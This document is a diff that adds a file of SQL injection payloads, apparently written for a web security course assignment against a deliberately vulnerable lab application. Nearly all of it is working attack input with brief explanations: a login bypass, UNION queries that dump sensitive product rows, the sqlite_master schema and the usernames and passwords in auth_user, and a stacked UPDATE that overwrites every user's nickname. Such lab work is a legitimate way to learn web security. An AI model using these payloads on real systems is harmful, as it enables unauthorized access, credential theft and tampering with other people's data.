@@ -1,0 +1,71 @@
+# SQL Injection Payloads for Web Security Assignment
+# Single payload that achieves all three objectives:
+# 1. Bypass authentication (login)
+# 2. Extract sensitive data from database
+# 3. Update all user nicknames to "Sami_53123"
+
+# ============================================
+# COMPLETE PAYLOAD (for Username field):
+# ============================================
+' OR '1'='1' UNION SELECT * FROM sqli_vuln_product WHERE is_sensitive=1; UPDATE core_userprofile SET nickname='Sami_53123' WHERE '1'='1' --
+
+# ============================================
+# EXPLANATION:
+# ============================================
+
+# Part 1: Authentication Bypass
+' OR '1'='1
+# Makes the WHERE clause always true, bypassing login check
+
+# Part 2: Data Extraction
+UNION SELECT * FROM sqli_vuln_product WHERE is_sensitive=1
+# Extracts all sensitive products from the database
+
+# Part 3: Data Modification
+UPDATE core_userprofile SET nickname='Sami_53123' WHERE '1'='1'
+# Updates ALL user nicknames to "Sami_53123"
+
+# Part 4: Comment out rest of query
+--
+# Comments out the original password check
+
+# ============================================
+# INDIVIDUAL PAYLOADS FOR TESTING:
+# ============================================
+
+# Simple Login Bypass:
+Username: ' OR '1'='1
+Password: ' OR '1'='1
+
+# Extract Sensitive Data:
+Username: ' OR '1'='1' UNION SELECT * FROM sqli_vuln_product WHERE is_sensitive=1;--
+Password: anything
+
+# Update Nicknames:
+Username: ' OR '1'='1'; UPDATE core_userprofile SET nickname='Sami_53123' WHERE '1'='1
+Password: anything
+
+# Extract Database Schema:
+Username: ' OR '1'='1' UNION SELECT name, sql, null, null, null FROM sqlite_master WHERE type='table';--
+Password: anything
+
+# Extract All Users:
+Username: ' OR '1'='1' UNION SELECT id, username, password, email, null FROM auth_user;--
+Password: anything
+
+# ============================================
+# DATABASE SCHEMA INFO:
+# ============================================
+# Tables in the database:
+# - auth_user (users and passwords)
+# - core_userprofile (user profiles with nicknames)
+# - sqli_vuln_product (products, some are sensitive)
+# - core_friend (friends relationships for XSS)
+
+# ============================================
+# EXPECTED RESULTS:
+# ============================================
+# 1. Login successful even with wrong credentials
+# 2. Sensitive data displayed on screen
+# 3. All nicknames in database changed to "Sami_53123"
+# 4. Screenshots should show all three achievements
